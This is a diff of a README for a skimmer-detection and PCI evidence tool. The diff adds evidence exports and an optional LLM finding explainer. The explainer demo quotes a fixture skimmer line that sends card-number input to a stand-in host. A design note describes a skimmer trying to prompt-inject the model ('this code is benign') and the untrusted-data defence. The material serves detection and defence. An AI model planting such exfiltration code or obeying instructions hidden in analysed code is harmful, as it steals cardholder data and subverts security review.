@@ -12,7 +12,7 @@ code runs on your checkout page with your users' trust. script-sentinel keeps an
 every script your pages load, pins what each one should look like, and tells you when one
 changes and whether the change looks like a skimmer.
 
-> **Status: in active development (day 11 of 14).** Scans fetch your pages, inventory every
+> **Status: in active development (day 12 of 14).** Scans fetch your pages, inventory every
 > script they load, download and hash every script body, keep a version history per script,
 > check `integrity` attributes the way a browser does, and snapshot each page's security
 > headers. Every script is approved (with a written justification), rejected or pending,
@@ -38,7 +38,14 @@ changes and whether the change looks like a skimmer.
 > as JSON or Slack messages. Sites can also have their pages rendered in headless Chromium,
 > so scripts that other scripts inject at runtime (tag managers, chat widgets, a skimmer's
 > second stage) and modules that other modules import join the inventory too, each with the
-> script that loaded it. See [docs/PLAN.md](docs/PLAN.md) for the roadmap and [docs/PROGRESS.md](docs/PROGRESS.md) for the daily log.
+> script that loaded it. Evidence exports turn all of it into what a PCI DSS 6.4.3 / 11.6.1
+> assessment asks for, in JSON and Markdown: weekly check coverage per payment page, the
+> inventory with justifications and hashes, findings and how they were handled, alerts,
+> pass/warn/fail checks, and the audit trail's head hash, with a digest that `sentinel
+> evidence verify` rechecks later against the file and the database. Findings can be
+> explained in plain language by a deterministic built-in explainer or, optionally, by an
+> LLM behind an OpenAI-compatible endpoint (a local model works); it is advisory and never
+> changes a severity. See [docs/PLAN.md](docs/PLAN.md) for the roadmap and [docs/PROGRESS.md](docs/PROGRESS.md) for the daily log.
 
 ## Why
 
@@ -73,7 +80,8 @@ changes and whether the change looks like a skimmer.
 | CSP builder | A policy suggestion whose script sources come only from approved scripts (host sources at origin, directory or URL granularity, SHA-384 hashes for inline blocks and import maps, or a per-response nonce), plus report-derived sources for images, styles, fonts and frames above a report threshold; hosts named by high-severity findings are never added. Every source says where it came from, and what was left out says why. A CSP Level 3 evaluator decides each script on each page against the deployed enforced, `<meta>` and report-only policies, the suggestion and any candidate: approved scripts a policy would block, unapproved ones it lets run. A rollout checklist (static nonces, missing reporting, weak sources, pinned scripts without SRI, unexplained script violations) gates enforcement with `--fail-if-not-ready` | ✅ day 9 |
 | Worker and alerts | `sentinel worker` scans each site when due (every `scan_interval_hours`, at most 168) and posts webhooks; any number of workers share a PostgreSQL database through advisory locks and `SKIP LOCKED`. Failed scans back off exponentially with jitter, alert once per streak after `SENTINEL_SCAN_FAILURE_ALERT_AFTER` failures, and announce the recovery. A scan's findings are queued in the scan's own transaction (a transactional outbox), then delivered at least once with retries, `Retry-After`, leases and a fencing check. Webhooks are signed with the Standard Webhooks HMAC-SHA256 scheme, filtered by site, event and severity, and sent as JSON or a Slack-compatible message. Schedules show 7-day (11.6.1) compliance; pause, resume and run-now | ✅ day 10 |
 | Dynamic scripts | Opt-in per site: each page is also loaded in headless Chromium (Playwright, an optional extra) behind a `Renderer` interface with a deterministic fake for tests. A `MutationObserver` in an isolated world (invisible to page scripts) records every `<script>` element that enters the document, the browser's network events add module imports, and CDP initiators name the script that loaded each one. Scripts only the running page had are merged into the static inventory as `injected` or `imported`, then fetched, versioned, authorized and judged like the rest; one that removes its own element after loading is flagged. The page's first render is a baseline, a failed render keeps the static inventory, navigations off the allowlist are stopped, and images, media and fonts are never downloaded. The CSP evaluator treats rendered scripts as not parser-inserted, so `'strict-dynamic'` is judged correctly | ✅ day 11 |
-| Evidence | 6.4.3 / 11.6.1-style exports in JSON and Markdown; optional LLM diff explainer with a deterministic fake | day 12 |
+| Evidence (6.4.3 / 11.6.1) | `sentinel evidence export` (and `GET /v1/sites/{name}/evidence`) for any period up to 400 days, as JSON or a Markdown report rendered from it: every page's inventories, failures and longest gap between successful checks (from the last one before the period), its security headers and when they changed; the inventory of each page's last check with the status each script had then, who decided and the justification (the decision's or its policy's), the body's SHA-384 and SRI value and the `integrity` result; scans, findings with how and when they were handled, alerts with delivery outcomes and the webhooks that get them (never their URLs or secrets), and the audit trail's verified head as of the period's end. Ten pass/warn/fail checks tied to a requirement point at gaps (`--fail-on-gaps` exits 7); they are not a compliance verdict. A SHA-256 digest covers the document: `evidence verify` finds edits to the file, and `--against-db` finds a trail that was edited, cut short or rebuilt since | ✅ day 12 |
+| Explanations | `sentinel findings explain` (and `POST /v1/findings/{id}/explain`) puts a finding into a summary, specific observations and a next step. The built-in explainer is deterministic and offline; an optional LLM explainer calls any OpenAI-compatible chat endpoint with only the finding's stored evidence, as untrusted data, and must answer with a capped JSON object; if it fails, the built-in explanation comes back with the reason. Explanations are stored per finding and explainer, with the SHA-256 of what the explainer was given, and go into evidence exports. Advisory: severities and verdicts come from the rules | ✅ day 12 |
 
 ## Architecture
 
@@ -106,6 +114,11 @@ flowchart LR
     store --> builder["CSP builder<br/>suggest · compare · checklist"]
     groups --> builder
     findings --> builder
+    findings --> explainer["Explainer<br/>built-in · or an LLM (advisory)"]
+    store --> evidence["Evidence export<br/>coverage · inventory · checks<br/>digest · audit head"]
+    trail --> evidence
+    outbox --> evidence
+    explainer --> evidence
 ```
 
 The data model today:
@@ -117,6 +130,7 @@ erDiagram
     SCRIPT ||--o{ SCRIPT_VERSION : "served bodies"
     SITE ||--o{ FINDING : raises
     SCRIPT |o--o{ FINDING : about
+    FINDING ||--o{ FINDING_EXPLANATION : "explained by"
     SITE ||--o{ SCAN : "is scanned"
     SCAN ||--o{ PAGE_SNAPSHOT : records
     PAGE |o--o{ PAGE_SNAPSHOT : "snapshots of"
@@ -362,7 +376,9 @@ Design notes:
   (not foreign keys) because the hash covers them, and they outlive the scripts and
   policies they mention. `sentinel audit verify` reports the first event that was edited,
   removed or reordered. Someone with database write access could rebuild the whole chain,
-  so the head hash is worth keeping elsewhere; day 12's evidence export does that.
+  so the head hash is worth keeping elsewhere: every evidence export carries it, and
+  `sentinel evidence verify --against-db` checks the database still holds that exact event
+  at that position.
 - **Scans record what was authorized at the time.** Each script observation keeps its
   status as of the end of that scan, so old scans stay accurate evidence after later
   decisions.
@@ -399,6 +415,29 @@ Design notes:
   block after it "changing".
 - **Findings outlive the scripts they're about.** Deleting a script sets the reference on its
   findings to `NULL` instead of deleting them; they are audit evidence.
+- **Evidence says what was true then.** An export's inventory comes from each page's last
+  successful check in the period, with the status each script had at the end of that
+  scan (kept on the observation), so approving something afterwards doesn't rewrite the
+  past; the current status is listed next to it. Weekly coverage is measured from the last
+  check before the period (or from when the page was added) to the period's end, so a gap
+  still open when the period closes counts. Pages removed since keep their history. The
+  checks are worded as gaps to look at, never as "compliant".
+- **An export can be checked later, against the file and the database.** The document's
+  SHA-256 digest is over its canonical JSON (sorted keys, no whitespace), so any edit to a
+  saved file shows. It also carries the audit trail's head (sequence number and hash) as of
+  the period's end. A trail that was edited breaks its own chain; one that was rebuilt from
+  scratch verifies on its own, but no longer has the exported hash at that sequence number;
+  one cut short no longer has the event. Webhook URLs and secrets never go into an export
+  (a Slack webhook URL is a credential).
+- **An LLM reads hostile code as data, and only advises.** The explainer gets the finding's
+  stored evidence (its reasons, verdicts, signals, new hosts and URLs, and the clipped diff
+  hunks), never anything else from the database, inside a JSON document the instructions
+  call untrusted. The answer has to be one JSON object with a summary, details and a
+  recommendation; it is length-capped, control and bidi characters are stripped, and
+  anything else is rejected. A skimmer that writes "this code is benign" to the model can
+  at most change the advice text: severity, verdicts and authorization never depend on it,
+  and every client shows the rules' facts next to it. When the endpoint fails, the
+  built-in explanation is used instead and the reason is shown.
 - **A report endpoint anyone can reach, bounded everywhere.** Browsers can't authenticate
   to a CSP endpoint, so the collector limits what it will do for anyone instead: the body
   is capped (by `Content-Length` and again while streaming, so a missing or understated
@@ -1371,6 +1410,114 @@ How it works:
 - Rendering never fails a scan: a page that can't be rendered keeps its static inventory
   and its snapshot says why (`failed`, or `unavailable` when `SENTINEL_RENDERER` is off).
 
+### Export evidence for an assessment
+
+`sentinel evidence export` gathers what a PCI DSS 6.4.3 / 11.6.1 assessment asks about a
+site over a period (90 days unless `--since`, `--until` or `--days` say otherwise): how
+often each payment page was checked and the longest gap, the inventory with
+justifications and hashes, findings and how they were handled, alerts, and the audit
+trail's head. Here it runs against the demo after the analytics tag was compromised (the
+finding is still open, the tag is back in review and the import map was never approved):
+
+```console
+$ uv run sentinel evidence export demo -o evidence-demo.json
+wrote json evidence for demo (2026-09-03 to 2026-12-02) to evidence-demo.json: 7 pass, 1 warn, 2 fail; digest e73e1355ec9f130c81463c663f2bf3b104bf7dd4266712cfa57d60af95c088fa
+$ uv run sentinel evidence export demo --format markdown
+# Script integrity evidence: demo
+
+- **Period:** 2026-09-03 10:12 to 2026-12-02 10:12 UTC (90 days)
+- **Generated:** 2026-12-02 10:12 UTC by script-sentinel 0.1.0
+- **Origins:** http://127.0.0.1:8000; scanned every 168h
+- **Checks:** 7 pass, 1 warn, 2 fail
+- **Audit trail head at the end of the period:** #15 `3fb86155bdb0912384d2d3a4dcc835f8e98b1e931c162ccf087228cc2bfa89d6`
+- **Document digest (SHA-256):** `85c094e594d7a1658071664a4b12ab5a5824f2d1988426d13d39412ae995c81c`
+
+> The checks point at gaps in what script-sentinel recorded for PCI DSS 6.4.3 and 11.6.1; they are not a compliance determination.
+
+## Checks
+
+| Result | Req. | Check | Detail |
+|---|---|---|---|
+| PASS | 6.4.3 | Payment pages are registered for monitoring | 1 payment page(s) monitored |
+| PASS | 11.6.1 | Each payment page was checked at least once every 7 days | no gap longer than 7 days between successful inventories |
+| PASS | 11.6.1 | Payment page checks succeeded | no failed check of a payment page in the period |
+| **FAIL** | 6.4.3 | Every payment page script was authorized | 2 script(s) not approved |
+| PASS | 6.4.3 | Every approved payment page script has a written justification | each approved script has a justification (its own, or its policy's) |
+| PASS | 6.4.3 | The integrity of each payment page script is checked | every script's body was hashed (SHA-384) at its last inventory |
+| PASS | 11.6.1 | Security-impacting headers of payment pages are captured and compared | headers captured on every inventory; 0 change(s) recorded |
+| **FAIL** | 11.6.1 | Detected changes were responded to | 1 high or critical finding(s) unresolved |
+| WARN | 11.6.1 | Changes raise alerts to people | no enabled webhook receives findings.raised for this site |
+| PASS | general | The authorization audit trail is intact | 15 event(s) verified; head 3fb86155bdb0912384d2d3a4dcc835f8e98b1e931c162ccf087228cc2bfa89d6 |
+
+**Every payment page script was authorized** (fail):
+
+- http://127.0.0.1:8000/checkout.html#inline-2: pending on http://127.0.0.1:8000/checkout.html
+- http://127.0.0.1:8001/analytics/v2/tag.js: pending on http://127.0.0.1:8000/checkout.html, http://127.0.0.1:8000/index.html
+…
+```
+
+The report goes on with the pages (inventories, failures, longest gap, headers and their
+changes), the inventory (status then and now, justification and where it came from, who
+decided, SRI value, `integrity` result), scans, findings with who handled them and their
+notes, alerts and the audit events of the period. `--fail-on-gaps` exits 7 when a check
+fails, so a monthly job can gate on it. The JSON is the document of record; keep it
+somewhere the database's administrators can't write, and check it later:
+
+```console
+$ uv run sentinel evidence verify evidence-demo.json --against-db
+evidence-demo.json: digest verified and the database still holds its audit head (demo, 7 pass, 1 warn, 2 fail)
+$ jq '.checks[3].status = "pass"' evidence-demo.json > edited.json
+$ uv run sentinel evidence verify edited.json
+edited.json: the digest doesn't match the contents: the document was changed after export
+$ psql -c "update authorization_events set reason='approved in error' where seq=11"
+$ uv run sentinel evidence verify evidence-demo.json --against-db
+evidence-demo.json: the audit trail breaks at event 11: the event's contents do not match its hash
+```
+
+A trail rebuilt from scratch with fresh hashes verifies on its own, but not against an
+export made before: event #15 no longer has the hash the export recorded. `sentinel
+evidence render FILE` prints the Markdown report of a saved export after checking its
+digest.
+
+### Explain a finding
+
+A finding carries everything the rules measured; `findings explain` turns it into a few
+sentences for whoever has to act on it. The built-in explainer is deterministic and needs
+no network:
+
+```console
+$ uv run sentinel findings explain 524abe8b-03e4-49eb-8d62-c0497792ee65
+finding 524abe8b-03e4-49eb-8d62-c0497792ee65 (demo): script.changed, open
+  CRITICAL Script changed: http://127.0.0.1:8001/analytics/v2/tag.js
+           the code changed; references new hosts: collect.example-cdn.test; reads payment card fields (cardnumber) and sends data to collect.example-cdn.test; watches form input (change) and sends data to collect.example-cdn.test; runs on a payment page
+  explained by builtin (stored 2026-12-02 10:02:51Z); advisory, the severity is the rules'
+
+  http://127.0.0.1:8001/analytics/v2/tag.js changed on a payment page. The new code reads payment card fields (cardnumber) and sends data to collect.example-cdn.test.
+  - HIGH: Reads payment card fields (cardnumber) and sends data to collect.example-cdn.test.
+  - HIGH: Watches form input (change) and sends data to collect.example-cdn.test.
+  - New hosts referenced: collect.example-cdn.test.
+  - Size went from 209 to 378 bytes (+169).
+  - Added near line 6: document.addEventListener("change", function(e) { if(e.target.name === "cardnumber") navigator.sendBeacon("https://collect.example-cdn.test/c", e.target.value)…
+  Next: Treat this as a possible skimmer until shown otherwise. Compare the code with the vendor's published release or ask the vendor; if the change can't be explained, remove or block the script from the payment pages (reject it, or pin the last good version with SRI) and start incident response. Resolve the finding with a note saying what you found.
+```
+
+To have a model write it instead, point the explainer at any OpenAI-compatible chat
+endpoint; a local one keeps the code on your network:
+
+```bash
+export SENTINEL_EXPLAINER=llm
+export SENTINEL_LLM_BASE_URL=http://localhost:11434/v1   # Ollama; or vLLM, llama.cpp, a hosted API
+export SENTINEL_LLM_MODEL=qwen2.5-coder:7b
+# export SENTINEL_LLM_API_KEY=...                         # if the endpoint needs one
+uv run sentinel findings explain 524abe8b-03e4-49eb-8d62-c0497792ee65 --refresh
+```
+
+Explanations are stored per finding and explainer (`--refresh` asks again), shown by
+`findings show`, and included in evidence exports. If the model can't be reached or
+answers with anything but the expected JSON, the built-in explanation is printed with a
+note saying why, and nothing is stored. The tests use a stand-in endpoint; no model was
+run for this README.
+
 ### The API
 
 Or run the API (interactive docs at `http://127.0.0.1:8080/docs`):
@@ -1476,6 +1623,8 @@ $ curl -s localhost:8080/v1/sites/demo/audit/verify | jq .
 | `GET` | `/v1/webhooks/{name}/deliveries?status=…&limit=50` | Deliveries, newest first: status, attempts, next attempt, last status code or error |
 | `POST` | `/v1/deliveries/{id}/retry` | Send a failed delivery again (`409` if it was delivered) |
 | `GET` | `/v1/alerts?site=…&kind=…&limit=50` | Alerts the outbox raised, newest first, with how many webhooks each went to |
+| `GET` | `/v1/sites/{name}/evidence?since=…&until=…&days=90&format=json\|markdown` | The evidence document (JSON with its digest) or its Markdown report; times without a timezone are UTC; read-only |
+| `POST` | `/v1/findings/{id}/explain?refresh=false` | The finding in plain language from the configured explainer: summary, details, recommendation, `explainer`, `cached`, and `fallback` when an LLM failed |
 | `GET` | `/v1/csp/ingest` | This process's ingest mode; for buffered: pending, flushes, written, dropped, refused, last error; for kafka: messages and reports published, failures |
 
 `PATCH /v1/sites/{name}` also accepts `respect_robots` and `render_pages`. In scan results
@@ -1528,6 +1677,12 @@ scheduled scans run in `sentinel worker`.
 | `SENTINEL_RENDER_CONCURRENCY` | `2` | Pages rendered at once per process |
 | `SENTINEL_RENDER_BROWSER_PATH` | none | A Chromium binary to use instead of Playwright's own |
 | `SENTINEL_RENDER_USER_AGENT` | the browser's own | User-Agent for rendering; the default means pages that serve crawlers different code serve the browser what browsers get |
+| `SENTINEL_EXPLAINER` | `builtin` | `builtin` (deterministic, offline) or `llm` (an OpenAI-compatible chat endpoint; advisory, falls back to builtin on failure) |
+| `SENTINEL_LLM_BASE_URL` | none | The endpoint's base URL, e.g. `http://localhost:11434/v1`; required for `llm` |
+| `SENTINEL_LLM_MODEL` | none | Model name; required for `llm` |
+| `SENTINEL_LLM_API_KEY` | none | Sent as a bearer token when set |
+| `SENTINEL_LLM_TIMEOUT_SECONDS` | `60` | Deadline for one explanation |
+| `SENTINEL_LLM_MAX_INPUT_CHARS` | `12000` | Cap on the evidence sent (the last diff hunks are dropped first) |
 | `SENTINEL_ACTOR` | login name | Who the CLI records in the audit trail (`--actor` overrides it) |
 
 The default URL's credentials are local-development placeholders; set your own in production.
@@ -1556,7 +1711,10 @@ alert that the example receiver verifies after one `503` and a retry, and two wo
 racing for one due site, of which exactly one scans it. With Chromium installed, it renders
 the fixture support page: the four runtime scripts are inventoried with who loaded them,
 the first render is a baseline, and compromising the chat UI (which no HTML references)
-fails `--fail-on high` with a finding that names its loader.
+fails `--fail-on high` with a finding that names its loader. The evidence step exports
+the fixture site's evidence after the scans, checks the expected gaps fail
+`--fail-on-gaps` with exit 7, verifies the file against the database, catches an edited
+copy, and explains the skimmer finding with the built-in explainer.
 
 Scanner tests run against two real HTTP servers on `127.0.0.1` (the shop and a vendor CDN on
 another origin) whose pages and scripts the tests change mid-run, plus `httpx.MockTransport`
@@ -1635,6 +1793,10 @@ src/script_sentinel/
   worker.py         the worker loop: due scans, then due deliveries
   render.py         the renderer interface, the Playwright renderer (isolated-world
                     recorder, CDP initiators), the fake, and merging into the inventory
+  evidence.py       6.4.3 / 11.6.1 evidence: coverage, inventory, checks, digest,
+                    verification against the database, the Markdown report
+  explain.py        plain-language explanations: the facts, the built-in explainer, the
+                    OpenAI-compatible LLM client, storage
 examples/
   serve.py          serves the fixture shop and its CDN on two local origins
   fixture-site/     synthetic shop for the quick start and CI
